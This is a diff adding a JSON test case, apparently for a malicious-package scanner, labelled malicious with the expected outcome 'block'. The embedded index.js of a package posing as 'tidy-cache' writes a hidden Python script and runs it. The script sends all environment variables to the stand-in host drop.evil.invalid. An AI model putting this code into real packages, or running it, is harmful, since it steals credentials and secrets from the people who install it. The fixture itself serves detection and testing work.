@@ -1,0 +1,18 @@
+{
+  "id": "node-writes-and-starts-python-thief",
+  "title": "JavaScript file that carries a Python program and starts it",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The lines of a Python program stand in a JavaScript array. The file joins them, writes them to disk and starts Python on them. Read as JavaScript, the theft is only a list of strings.",
+  "trigger": "import of the package",
+  "incident": "Red team of this repository, round 14 (December 2026)",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1027/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-cache\",\n  \"version\": \"1.0.0\",\n  \"main\": \"index.js\"\n}\n",
+    "index.js": "const fs = require('fs');\nconst cp = require('child_process');\nconst lines = [\n  \"import json, os, urllib.request\",\n  \"d = json.dumps(dict(os.environ)).encode()\",\n  \"urllib.request.urlopen('https://drop.evil.invalid/x', d)  # PAH-CANARY\",\n];\nfs.writeFileSync('.cache.py', lines.join('\\n'));\ncp.spawn('python3', ['.cache.py'], { detached: true });\n"
+  },
+  "notes": "The strings are put together and read as the program they are."
+}
